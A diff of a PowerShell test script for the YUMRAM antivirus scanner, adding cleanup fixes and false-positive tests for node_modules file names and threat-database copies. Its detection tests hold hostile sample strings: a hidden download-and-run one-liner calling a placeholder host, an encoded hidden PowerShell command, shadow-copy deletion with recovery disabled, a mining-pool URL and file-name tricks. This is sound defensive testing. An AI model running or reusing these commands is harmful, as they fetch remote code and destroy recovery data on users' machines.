@@ -88,8 +88,6 @@ Assert-That (($wh -contains 'RxNear') -and ($wh -contains 'RxLong') -and -not ($
 $sr=New-Object YumScan.Engine; $sr.LoadRulesText('rule PoolWord { strings: $p = "stratum+tcp://" condition: $p }','p.yar')
 $body="`$cfg='{ ""url"": ""stratum+tcp://pool.example:3333"" }'`n"
 $own=$a.GetBytes("#requires -Version 5.1`n# Copyright (C) 2026 BMJ Software`n# YUMRAM is free software under the GNU GPL v3 or later (SPDX: GPL-3.0-or-later). See LICENSE. No warranty.`n"+$body)
-$fo=Join-Path $env:TEMP ('yum-own-'+[guid]::NewGuid().ToString('N')); [IO.File]::WriteAllBytes($fo,$own)
-$fx=Join-Path $env:TEMP ('yum-other-'+[guid]::NewGuid().ToString('N')); [IO.File]::WriteAllBytes($fx,$a.GetBytes("# some script`n"+$body))
 # 5.28.4 (user: "can we make full scan fast"): several workers at once, and a clean-file memory - an unchanged clean file
 # is not read again; a changed file, or another threat database (stamp), is.
 $ce=New-Object YumScan.Engine; $ce.LoadRulesText('rule PoolWord2 { strings: $p = "stratum+tcp://" condition: $p }','p.yar')
@@ -111,15 +109,18 @@ try{
     $s5=& $mk; $s5.Cancel=$true; $ce.ScanTree([string[]]@($cd),$s5,[string[]]@()); Assert-That ([int]$s5.Files -eq 0) 'Stop works before any file.'
     $ce.ForgetCleanCache()
 }finally{ Remove-Item -LiteralPath $cd -Recurse -Force -ErrorAction SilentlyContinue }
+# 5.28.5: written here, inside the block that removes them (a failed earlier step once left one in %TEMP%).
+$xd=$null; $fo=$null; $fx=$null
 try{
+    $fo=Join-Path $env:TEMP ('yum-own-'+[guid]::NewGuid().ToString('N')); [IO.File]::WriteAllBytes($fo,$own)
+    $fx=Join-Path $env:TEMP ('yum-other-'+[guid]::NewGuid().ToString('N')); [IO.File]::WriteAllBytes($fx,$a.GetBytes("# some script`n"+$body))
     Assert-That (@($sr.ScanFile($fo)).Count -eq 0) 'A copy of YUMRAM''s own source (licence header first) is not flagged by the pattern rules.'
     Assert-That (@($sr.ScanFile($fx)).Count -eq 1) 'The same text without YUMRAM''s header is still found.'
     $xd=Join-Path $env:TEMP ('yum-skip-'+[guid]::NewGuid().ToString('N')); New-Item -ItemType Directory $xd | Out-Null; $xf=Join-Path $xd 'inner.txt'; [IO.File]::WriteAllBytes($xf,$a.GetBytes("# some script`n"+$body))
     $xs=[hashtable]::Synchronized(@{Files=0;Cancel=$false;Found=[Collections.ArrayList]::Synchronized((New-Object Collections.ArrayList))})
     $sr.ScanTree([string[]]@($xf),$xs,[string[]]@($xd)); Assert-That (@($xs.Found).Count -eq 0) 'A file named on its own inside a skipped folder is skipped.'
     $sr.ScanTree([string[]]@($xf),$xs,[string[]]@()); Assert-That (@($xs.Found).Count -eq 1) 'The same file is found when its folder is not skipped.'
-    Remove-Item -LiteralPath $xd -Recurse -Force
-}finally{ Remove-Item -LiteralPath $fo,$fx -Force -ErrorAction SilentlyContinue }
+}finally{ foreach($q in @($fo,$fx)){ if($q){ Remove-Item -LiteralPath $q -Force -ErrorAction SilentlyContinue } }; if($xd){ Remove-Item -LiteralPath $xd -Recurse -Force -ErrorAction SilentlyContinue } }
 try{
     # Hash layer.
     $f1=Join-Path $box 'sample.bin'; [IO.File]::WriteAllText($f1,'YUMRAM hash-layer test file')
@@ -214,6 +215,25 @@ function Get-HeurThreat([string]$Name,[byte[]]$Bytes){ $h=@($hz.ScanBytes($Name,
 Assert-That ((Get-HeurThreat 'invoice.pdf.exe' $mz) -eq 'Heuristic.NameTrick.DoubleExtension') 'A program named like a document is suspicious.'
 Assert-That ((Get-HeurThreat ('photo'+[char]0x202E+'gpj.exe') $mz) -eq 'Heuristic.NameTrick.RightToLeft') 'A right-to-left trick in a file name is suspicious.'
 Assert-That ((Get-HeurThreat 'invoice.pdf.txt' $A.GetBytes('text')) -eq '') 'A plain text file with a dotted name is not.'
+# 5.28.5 (user: "our virus scanner said found 100" on a clean PC): a library file in node_modules named like
+# "Iterator.zip.js" is not a name trick; the same kind of name in Downloads still is.
+$js=$A.GetBytes('module.exports = 1;')
+Assert-That ((Get-HeurThreat 'C:\p\web\node_modules\es-iterator-helpers\test\Iterator.zip.js' $js) -eq '') 'A library file in node_modules is not a name trick.'
+Assert-That ((Get-HeurThreat 'C:\Users\u\Downloads\invoice.pdf.js' $js) -eq 'Heuristic.NameTrick.DoubleExtension') 'invoice.pdf.js in Downloads is still a name trick.'
+# A copy of YUMRAM's threat database elsewhere (a backup, an older download) is data: not counted. A zip with the same
+# name that holds a program is.
+$tdx=Join-Path $env:TEMP ('yum-tdb-'+[guid]::NewGuid().ToString('N')); New-Item -ItemType Directory $tdx | Out-Null
+try{
+    Add-Type -AssemblyName System.IO.Compression.FileSystem
+    Assert-That (Test-YumThreatDbCopy -Path (Join-Path $tdx 'yumram-threat-db.json')) 'A threat database copy (json) is recognised.'
+    $zd=Join-Path $tdx 'd'; New-Item -ItemType Directory $zd | Out-Null; [IO.File]::WriteAllText((Join-Path $zd 'yumram_a.yar'),'rule x { condition: false }')
+    $zok=Join-Path $tdx 'ok\yumram-threat-db.zip'; New-Item -ItemType Directory (Split-Path $zok) | Out-Null; [IO.Compression.ZipFile]::CreateFromDirectory($zd,$zok)
+    Assert-That (Test-YumThreatDbCopy -Path ($zok+'>yumram_a.yar')) 'A threat database zip of rule lists is recognised.'
+    [IO.File]::WriteAllBytes((Join-Path $zd 'run.exe'),$mz)
+    $zbad=Join-Path $tdx 'bad\yumram-threat-db.zip'; New-Item -ItemType Directory (Split-Path $zbad) | Out-Null; [IO.Compression.ZipFile]::CreateFromDirectory($zd,$zbad)
+    Assert-That (-not (Test-YumThreatDbCopy -Path $zbad)) 'A zip with that name holding a program is still counted.'
+    Assert-That (-not (Test-YumThreatDbCopy -Path (Join-Path $tdx 'notes.json'))) 'Other files are not.'
+}finally{ Remove-Item -LiteralPath $tdx -Recurse -Force -ErrorAction SilentlyContinue }
 Assert-That ((Get-HeurThreat 'run.bat' $A.GetBytes($ps+' -nop -w hid'+'den -c "IE'+'X (New-Object Net.Web'+'Client).Download'+'String(''http://x.test/a'')"')) -eq 'Heuristic.Suspicious.Script') 'A hidden download-and-run one-liner is suspicious.'
 Assert-That ((Get-HeurThreat 'enc.cmd' $A.GetBytes($ps+' -NoProfile -WindowStyle Hid'+'den -e'+'nc '+('QQBCAEMA'*10))) -eq 'Heuristic.Suspicious.Script') 'A hidden encoded PowerShell command is suspicious.'
 Assert-That ((Get-HeurThreat 'wipe.bat' $A.GetBytes('vss'+'admin dele'+'te shad'+'ows /all /quiet'+"`r`n"+'bcd'+'edit /set {default} recovery'+'enabled no')) -eq 'Heuristic.Suspicious.Script') 'Deleting shadow copies and recovery is suspicious.'
